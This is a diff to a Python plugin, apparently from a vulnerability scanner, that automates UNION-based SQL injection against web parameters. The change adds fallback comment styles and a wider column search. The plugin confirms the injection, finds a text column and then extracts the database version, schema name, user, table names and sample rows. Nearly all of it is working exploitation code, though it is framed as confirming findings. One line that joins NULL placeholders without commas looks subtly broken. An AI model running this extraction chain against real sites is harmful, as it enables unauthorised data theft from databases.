@@ -5,7 +5,8 @@ closing payload reverses. The second matters because plenty of PHP endpoints
 swallow the driver error and only return a shorter page or a 500.
 
 Spaces are encoded as %20 rather than +, because this class of endpoint does not
-decode + back into a space, which silently breaks every comment.
+decode + back into a space, which silently breaks every comment. Three comment
+shapes are tried in turn, since a single one does not work everywhere.
 
 The chain then runs unattended: count the columns with ORDER BY, build a UNION
 that renders, find the column that takes text, then pull version, schema name,
@@ -27,9 +28,11 @@ from core.plugin_api import Severity
 
 MAX_ENDPOINTS = 4
 MAX_PARAMS = 10
-MAX_COLUMNS = 12
+MAX_COLUMNS = 30
 MAX_TABLES = 12
 MAX_ROWS = 5
+
+COMMENTS = ("-- -", "#", "/* - */")
 
 MARKERS = (
     "you have an error in your sql syntax",
@@ -121,7 +124,7 @@ class SqliDump(PocPlugin):
     id = "poc.sqli_dump"
     name = "SQL injection (extraction)"
     description = "Confirms the break, then reads version, schema, tables and rows."
-    version = "1.2.0"
+    version = "1.3.0"
     order = 42
     needs = ("crawl",)
 
@@ -136,9 +139,9 @@ class SqliDump(PocPlugin):
             found = self._break(ctx, url, diag)
             if found is None:
                 continue
-            name, quote, base, mode = found
+            name, quote_char, base, mode, comment = found
             try:
-                self._exploit(ctx, url, name, quote, base, mode)
+                self._exploit(ctx, url, name, quote_char, base, mode, comment)
             finally:
                 _artifact(ctx, "sqli-break.txt", "\n".join(diag))
             return
@@ -190,39 +193,42 @@ class SqliDump(PocPlugin):
                                 + " no-change")
                     continue
 
-                healed = ctx.http.get(
-                    _rebuild(url, name, original + quote_char + "-- -"))
-                if healed is None or healed.error or healed.blocked:
-                    diag.append(name + quote_char + " mode=" + mode
-                                + " healed-unreachable")
-                    continue
-                if not _restored(base, healed):
-                    if mode == "delta" or _marker(healed.text):
-                        diag.append(name + quote_char + " mode=" + mode
-                                    + " healed=" + str(healed.status) + "/"
-                                    + str(_size(healed)) + " not-restored")
+                for comment in COMMENTS:
+                    healed = ctx.http.get(
+                        _rebuild(url, name,
+                                 original + quote_char + comment))
+                    if healed is None or healed.error or healed.blocked:
                         continue
-                diag.append(name + quote_char + " mode=" + mode + " healed="
-                            + str(healed.status) + "/" + str(_size(healed))
-                            + " MATCH")
-                return name, quote_char, base, mode
+                    if _restored(base, healed):
+                        diag.append(name + quote_char + " mode=" + mode
+                                    + " comment=" + repr(comment) + " healed="
+                                    + str(healed.status) + "/"
+                                    + str(_size(healed)) + " MATCH")
+                        return name, quote_char, base, mode, comment
+                    if mode == "error" and not _marker(healed.text):
+                        diag.append(name + quote_char + " mode=" + mode
+                                    + " comment=" + repr(comment)
+                                    + " marker-gone MATCH")
+                        return name, quote_char, base, mode, comment
+                diag.append(name + quote_char + " mode=" + mode
+                            + " no comment healed")
         return None
 
     # -- extraction ------------------------------------------------------ #
 
     def _union(self, url: str, name: str, original: str, quote_char: str,
-               select: str) -> str:
+               select: str, comment: str) -> str:
         payload = (f"{original}{quote_char}{SPACE}AND 1=2{SPACE}UNION{SPACE}"
-                   f"SELECT{SPACE}{select}-- -")
+                   f"SELECT{SPACE}{select}{comment}")
         return _rebuild(url, name, payload)
 
     def _columns(self, ctx: PocContext, url: str, name: str, original: str,
-                 quote_char: str, base, mode: str) -> int:
+                 quote_char: str, base, mode: str, comment: str) -> int:
         width = 0
         for count in range(1, MAX_COLUMNS + 1):
             probe = ctx.http.get(
                 _rebuild(url, name,
-                         f"{original}{quote_char}{SPACE}ORDER BY {count}-- -"))
+                         f"{original}{quote_char}{SPACE}ORDER BY {count}{comment}"))
             if probe is None or probe.error or probe.blocked:
                 break
             if mode == "error":
@@ -235,12 +241,13 @@ class SqliDump(PocPlugin):
         return width
 
     def _text_column(self, ctx: PocContext, url: str, name: str,
-                     original: str, quote_char: str, width: int) -> int:
+                     original: str, quote_char: str, width: int,
+                     comment: str) -> int:
         for index in range(width):
             cells = ["NULL"] * width
             cells[index] = f"0x{SEP.encode().hex()}"
             probe = ctx.http.get(self._union(url, name, original, quote_char,
-                                             ",".join(cells)))
+                                             ",".join(cells), comment))
             if probe is None or probe.error or probe.blocked:
                 continue
             if SEP in probe.text:
@@ -248,21 +255,23 @@ class SqliDump(PocPlugin):
         return -1
 
     def _read(self, ctx: PocContext, url: str, name: str, original: str,
-              quote_char: str, width: int, index: int, expression: str) -> str:
+              quote_char: str, width: int, index: int, expression: str,
+              comment: str) -> str:
         cells = ["NULL"] * width
         cells[index] = (f"CONCAT(0x{SEP.encode().hex()},{expression},"
                         f"0x{SEP.encode().hex()})")
         probe = ctx.http.get(self._union(url, name, original, quote_char,
-                                         ",".join(cells)))
+                                         ",".join(cells), comment))
         if probe is None or probe.error or probe.blocked:
             return ""
         values = _extract(probe.text)
         return values[0] if values else ""
 
     def _exploit(self, ctx: PocContext, url: str, name: str, quote_char: str,
-                 base, mode: str) -> None:
+                 base, mode: str, comment: str) -> None:
         original = _value(url, name)
-        width = self._columns(ctx, url, name, original, quote_char, base, mode)
+        width = self._columns(ctx, url, name, original, quote_char, base, mode,
+                              comment)
         if not width:
             ctx.emit(
                 title=f"SQL injection in '{name}' but column count failed",
@@ -277,7 +286,8 @@ class SqliDump(PocPlugin):
                 cwe="CWE-89", owasp="A03:2021", tags=["sqli", name])
             return
 
-        index = self._text_column(ctx, url, name, original, quote_char, width)
+        index = self._text_column(ctx, url, name, original, quote_char, width,
+                                  comment)
         if index < 0:
             ctx.emit(
                 title=f"SQL injection in '{name}', UNION renders but no text column",
@@ -294,7 +304,7 @@ class SqliDump(PocPlugin):
 
         def read(expression: str) -> str:
             return self._read(ctx, url, name, original, quote_char, width, index,
-                              expression)
+                              expression, comment)
 
         version = read("@@version")
         schema = read("DATABASE()")
@@ -304,10 +314,10 @@ class SqliDump(PocPlugin):
         tables = [item for item in tables_raw.split(",") if item.strip()][:MAX_TABLES]
 
         report = [f"parameter : {name}", f"quote     : {quote_char or 'none'}",
-                  f"signal    : {mode}", f"columns   : {width}",
-                  f"text col  : {index}", f"version   : {version}",
-                  f"database  : {schema}", f"user      : {user}",
-                  f"tables    : {', '.join(tables)}", ""]
+                  f"comment   : {comment}", f"signal    : {mode}",
+                  f"columns   : {width}", f"text col  : {index}",
+                  f"version   : {version}", f"database  : {schema}",
+                  f"user      : {user}", f"tables    : {', '.join(tables)}", ""]
 
         for table in tables[:3]:
             columns_raw = read(
@@ -334,8 +344,9 @@ class SqliDump(PocPlugin):
         ctx.emit(
             title=f"SQL injection in '{name}' extracts database content",
             severity=Severity.CRITICAL, status=Status.CONFIRMED, confidence="high",
-            category="poc.sqli", url=self._union(url, name, original, quote_char,
-                                                 "NULL" * width),
+            category="poc.sqli",
+            url=self._union(url, name, original, quote_char, "NULL" * width,
+                            comment),
             method="GET",
             evidence=ctx.evidence_block(base, base) + "\n\n=== extraction ===\n" + body,
             description=f"Parameter '{name}' is concatenated into the query. "
